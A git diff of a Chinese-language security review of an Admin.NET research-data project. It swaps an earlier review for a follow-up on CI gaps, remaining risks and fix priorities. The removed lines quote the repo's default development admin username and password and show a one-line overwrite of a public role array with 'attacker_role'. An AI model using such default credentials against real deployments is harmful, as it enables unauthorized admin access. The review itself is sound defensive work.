+不连接测试数据库
+排除 Live 测试
+```
+
+后端测试过滤器也只覆盖：
 
 ```text
 Admin.NET.Test.XinYi.Domain
 XyHttpForbiddenContractTests
 ```
 
-并且文件开头明确声明：
+
+
+因此当前 CI 无法证明：
+
+* SqlSugar 查询能够被真实数据库正确翻译；
+* CAS 状态更新在数据库上符合预期；
+* 重复审批已被阻止；
+* 删除流程能够正确处理所有关联表；
+* Worker 多实例和崩溃恢复有效；
+* 文件生成、数据库状态和审计记录具有一致性；
+* 大型 `Contains` 查询不会超过数据库限制；
+* 导出和下载的完整链路可运行。
+
+建议新增真实数据库集成测试层，至少覆盖：
 
 ```text
-不启动全站
-不连测试库
-排除需要 Live 环境的测试
+ExportApprovalStateMachineTests
+ExportWorkerClaimConcurrencyTests
+ExportWorkerLeaseRecoveryTests
+ComplianceDeletionTests
+ProjectIsolationTests
+ExportFileLifecycleTests
+DownloadAuditIntegrityTests
 ```
-
-
-
-这意味着以下关键问题无法由当前 CI 捕获：
-
-* SqlSugar 查询表达式是否能被真实数据库翻译；
-* 导出 Worker 是否会重复领取任务；
-* 数据库事务是否正确；
-* 审批状态转换是否存在竞态；
-* 项目隔离是否在真实 SQL 中有效；
-* 文件加密读写是否兼容；
-* 前后端 API DTO 是否匹配；
-* SeedData 是否能成功初始化；
-* 删除、撤回、过期等并发逻辑。
-
-### 建议的测试分层
-
-```text
-L0：Domain 纯函数测试
-L1：Application Service 测试
-L2：真实数据库容器集成测试
-L3：HTTP API 契约测试
-L4：前端单元测试
-L5：Playwright 关键流程
-L6：安全回归测试
-```
-
-最低限度应在 PR 中运行：
-
-* PostgreSQL/MySQL/实际目标数据库容器；
-* 迁移或建表；
-* SeedData；
-* 项目越权测试；
-* Export Worker 双实例竞争测试；
-* AES-GCM 篡改测试；
-* CSV Injection 单元测试。
 
 ---
 
-# 五、权限与配置问题
+# 六、做得较好的部分
 
-## 11. 公开仓库内保留默认管理员账号和密码
+当前代码已经表现出几项明显优点。
 
-**严重程度：P1，是否构成实际漏洞取决于部署**
+## 1. 对上一轮问题的修复不是表面改名
 
-`.env.development` 中存在：
+AES-GCM、AAD、HMAC 伪匿名、HMAC 水印、CSV 消毒、CAS、FrozenSet 都是真正落到代码和测试里的修复，不是只修改文档。
 
-```text
-VITE_DEFAULT_USER = superAdmin.NET
-VITE_DEFAULT_USER_PASSWORD = Admin.NET++010101
-```
+## 2. Context 拆分方向正确
 
-
-
-这不一定代表生产密码泄漏，因为它位于 development 配置。但它会造成明显的部署风险：
-
-* 开发人员误用默认种子密码；
-* 测试环境直接暴露公网；
-* 演示环境长期不改密码；
-* 默认密码进入浏览器前端代码；
-* 攻击者优先尝试该凭据。
-
-### 建议
-
-* 删除默认密码自动填充；
-* Seed 用户首次登录强制改密；
-* 生产启动时检测默认密码并拒绝启动；
-* 超级管理员使用随机初始化密码；
-* 初始化密码通过一次性 secret 注入；
-* 在 CI 中扫描默认凭据；
-* 检查历史提交中是否还存在真实密钥。
-
-这条不能简单表述为“已经泄露了生产管理员密码”；目前只能证明仓库公开保存了默认开发凭据。
-
----
-
-## 12. 角色白名单数组并不是真正不可变
-
-**严重程度：P2 / Medium**
-
-代码注释称：
+`XinYi/Contexts` 已按：
 
 ```text
-static readonly string[]：初始化后不可修改
+Compliance
+Operation
+ParticipantManagement
+RiskManagement
+ScaleAssessment
+SchoolManagement
+Training
 ```
 
-但这是错误的 C# 语义理解。
+拆分业务上下文，明显优于把所有功能塞进一个巨大 Service。([GitHub][5])
 
-```csharp
-public static readonly string[] AdminRoleCodes = ...
-```
+## 3. 项目级权限过滤意识较强
 
-`readonly` 只阻止字段被重新赋值，不能阻止数组内容被修改：
+合规查询和下载普遍先获得当前用户可访问项目列表，再按 `ProjectId` 过滤。PI 也被限制在自身关联项目范围内。
 
-```csharp
-XyResearchAccessPolicy.AdminRoleCodes[0] = "attacker_role";
-```
+## 4. 安全注释大多与真实实现一致
 
-而这些数组还是 `public`。
-
-这会使权限策略成为全局可变状态：
-
-* 测试可能污染其他测试；
-* 插件或应用层代码可意外修改；
-* 权限判断不再是纯函数；
-* 注释与真实语义不一致。
-
-### 修复
-
-使用：
-
-```csharp
-public static ImmutableArray<string> AdminRoleCodes { get; } =
-[
-    SchoolAdminRoleCode,
-    SystemAdminRoleCode
-];
-```
-
-或者：
-
-```csharp
-public static IReadOnlySet<string> AdminRoleCodes { get; } =
-    new HashSet<string>(StringComparer.OrdinalIgnoreCase)
-    {
-        SchoolAdminRoleCode,
-        SystemAdminRoleCode
-    }.ToFrozenSet(StringComparer.OrdinalIgnoreCase);
-```
-
-在 .NET 8/10 中，权限白名单更适合 `FrozenSet<string>`。
-
----
-
-# 六、架构与可维护性评价
-
-## 做得比较好的部分
-
-### 1. 业务模块已经形成明显边界
-
-`XinYi` 目录按上下文、领域、实体、任务、服务和共享能力拆分，不是所有代码都塞在 Controller 或单个 Service 中。([GitHub][1])
-
-### 2. 安全边界注释相对诚实
-
-`XyTrialIntegrity` 没有虚假声称浏览器 HMAC 能解决所有客户端篡改，而是明确写出了不能防御持有 token 的终端用户。([GitHub][3])
-
-这是好的工程习惯：威胁模型必须比“用了 HMAC，所以安全”更精确。
-
-### 3. 导出路径存在基础穿越防护
-
-代码进行了：
-
-* 相对路径规范化；
-* 拒绝 `.` 和 `..` 路径段；
-* `Path.GetFullPath`；
-* 根目录包含校验；
-* 文件名 `Path.GetFileName` 处理。
-
-
-
-虽然还可以进一步处理符号链接和根目录前缀边界，但基础方向是正确的。
-
-### 4. 项目级过滤意识较强
-
-导出查询大量使用：
-
-```csharp
-Where(u => u.ProjectId == projectId)
-```
-
-个人数据查询也将 `ProjectId` 和 `ParticipantId` 绑定查询。
-
-这比仅通过前端菜单控制权限可靠得多。后续需要使用集成测试验证每个跨表查询都没有项目穿透。
+例如 Trial HMAC 的局限、AES-GCM 的 AAD 边界、多实例 CAS 的必要性，都在代码中明确解释。这比写“军工级加密”“绝对防篡改”之类不准确说明可靠得多。
 
 ---
 
 # 七、建议整改顺序
 
-## 第一批：上线前必须完成
+## 第一优先级：上线前
 
-1. AES-CBC 改为带认证的 `AES-GCM`；
-2. 禁止下载任何未加密导出文件；
-3. Worker 增加原子领取、lease 和幂等；
-4. Trial/量表导出改为流式处理；
-5. 修复 CSV Formula Injection；
-6. 伪匿名 Key 改为带秘密的 HMAC；
-7. 提交 `pnpm-lock.yaml`，恢复可重复 CI；
-8. 删除默认密码自动填充；
-9. 增加真实数据库集成测试。
+1. 为导出审批和数据申请建立严格状态机与 CAS；
+2. 删除客户端可调用的权威 `download-log` 写接口；
+3. 通过可信代理中间件解析客户端 IP；
+4. 为 Worker 增加 lease、心跳、超时回收和重试次数；
+5. 拆分科研去标识化导出和个人数据访问导出；
+6. 明确定义“删除、匿名化、撤回、科研保留”的区别；
+7. 清理自由文本和准标识符的默认导出。
 
-## 第二批：一个迭代内完成
+## 第二优先级：正式大规模数据前
 
-1. 角色数组改为 `FrozenSet` 或 `ImmutableArray`；
-2. 全部时间改为 UTC，并注入 `TimeProvider`；
-3. 文件写入采用临时文件加原子重命名；
-4. Export manifest 增加数字签名；
-5. 将导出密钥、签名密钥、伪匿名密钥分离；
-6. 增加密钥版本与轮换机制；
-7. 对审计日志定义稳定的事件类型和结构化字段；
-8. 增加并发、取消、重试、超时测试。
+1. 改为流式或分块导出；
+2. 所有数据集增加行数和字节数上限；
+3. 临时文件写入后原子发布；
+4. 下载改为流式响应；
+5. 优化 Cronbach α 数据组织；
+6. 将完整性统计改为数据库侧聚合；
+7. 增加真实数据库集成测试。
 
-## 第三批：架构治理
+## 第三优先级：密钥与长期运维
 
-1. 继续拆分遗留超大 Service；
-2. 明确 Domain、Application、Infrastructure 依赖方向；
-3. 把导出设计为独立 bounded context；
-4. 把科研统计计算与导出编排分离；
-5. 建立数据分级、字段最小化和导出策略对象；
-6. 对正式科研数据建立可复现版本快照。
-
----
+1. 加入 `KeyId` 和密钥环；
+2. 禁止弱口令型密钥材料；
+3. 关闭遗留 `XYENC1`；
+4. 建立导出文件和临时文件清理任务；
+5. 增加依赖漏洞扫描、Secret scanning 和 CodeQL；
+6. 将所有安全状态转换和审计事件纳入回归测试。
 
 # 最终判断
 
-当前项目的主要问题不是“没有架构”，而是：
+当前仓库已经修复了上一版审查中大部分明确的密码学和基础工程问题。尤其是：
 
-> **架构意图明显强于底层安全与运行时实现。**
+```text
+AES-CBC -> AES-GCM
+普通 SHA -> HMAC
+扩展名判断 -> Magic 判断
+进程内互斥 -> 数据库 CAS
+可变数组 -> FrozenSet
+缺少锁文件 -> 已提交锁文件
+```
 
-代码中有大量关于合规、不可变、函数式核心、科研完整性和安全边界的说明，但一些真正决定安全性的细节仍未达到说明文字所暗示的成熟度：
+这些改动是实质性的。
 
-* “AES-256”不等于文件不可篡改；
-* “HMAC”不等于能防止浏览器用户造假；
-* “SHA-256 pseudonym”不等于安全去标识化；
-* “Concurrent=false”不等于分布式唯一执行；
-* “readonly array”不等于不可变集合；
-* “有 CI 文件”不等于 CI 可以成功运行；
-* “有测试目录”不等于关键数据库链路已被验证。
+但项目目前最危险的地方已经不再是“加密算法选错”，而是更难察觉的系统性问题：
 
-因此，我会将该仓库判定为：
+> **文件被正确加密了，但导出的字段仍可能重新识别个人；任务可以被重复审批；下载审计可以被人为制造；Worker 崩溃后不能自动恢复；大数据仍被整体装入内存；所谓删除也没有覆盖完整数据关系链。**
 
-> **设计基础良好、已超过普通原型，但还处于需要一次系统性安全与可靠性加固的 Beta 阶段。**
+所以新的准确结论是：
 
-[1]: https://github.com/Zch333/LIUYUXIN/tree/master/Admin.NET-v2/Admin.NET/Admin.NET.Application/XinYi "LIUYUXIN/Admin.NET-v2/Admin.NET/Admin.NET.Application/XinYi at master · Zch333/LIUYUXIN · GitHub"
-[2]: https://learn.microsoft.com/en-us/dotnet/api/system.security.cryptography.aesgcm?view=net-10.0&utm_source=chatgpt.com "AesGcm Class (System.Security.Cryptography) | Microsoft Learn"
-[3]: https://github.com/Zch333/LIUYUXIN/blob/master/Admin.NET-v2/Admin.NET/Admin.NET.Application/XinYi/Domain/XyTrialIntegrity.cs "LIUYUXIN/Admin.NET-v2/Admin.NET/Admin.NET.Application/XinYi/Domain/XyTrialIntegrity.cs at master · Zch333/LIUYUXIN · GitHub"
-[4]: https://owasp.org/www-community/attacks/CSV_Injection?utm_source=chatgpt.com "CSV Injection | OWASP Foundation"
-[5]: https://github.com/Zch333/LIUYUXIN/tree/master/Admin.NET-v2/Web "LIUYUXIN/Admin.NET-v2/Web at master · Zch333/LIUYUXIN · GitHub"
-[6]: https://pnpm.io/10.x/cli/install?utm_source=chatgpt.com "pnpm install | pnpm"
-[7]: https://github.com/Zch333/LIUYUXIN/actions "Workflow runs · Zch333/LIUYUXIN · GitHub"
+> **技术架构和密码学基础已经达到较好的 Beta 水平，但隐私语义、审批状态机、审计证据链和生产级故障恢复尚未达到正式敏感科研系统的上线标准。**
+
+[1]: https://github.com/Zch333/LIUYUXIN/actions "Workflow runs · Zch333/LIUYUXIN · GitHub"
+[2]: https://learn.microsoft.com/en-us/aspnet/core/host-and-deploy/proxy-load-balancer?view=aspnetcore-10.0&utm_source=chatgpt.com "Configure ASP.NET Core to work with proxy servers and load balancers | Microsoft Learn"
+[3]: https://learn.microsoft.com/en-us/dotnet/api/system.security.cryptography.aesgcm.encrypt?view=net-7.0&utm_source=chatgpt.com "AesGcm.Encrypt Method (System.Security.Cryptography) | Microsoft Learn"
+[4]: https://learn.microsoft.com/en-us/dotnet/api/system.io.file.move?view=net-10.0&utm_source=chatgpt.com "File.Move Method (System.IO) | Microsoft Learn"
+[5]: https://github.com/Zch333/LIUYUXIN/tree/main/Admin.NET-v2/Admin.NET/Admin.NET.Application/XinYi/Contexts "LIUYUXIN/Admin.NET-v2/Admin.NET/Admin.NET.Application/XinYi/Contexts at main · Zch333/LIUYUXIN · GitHub"
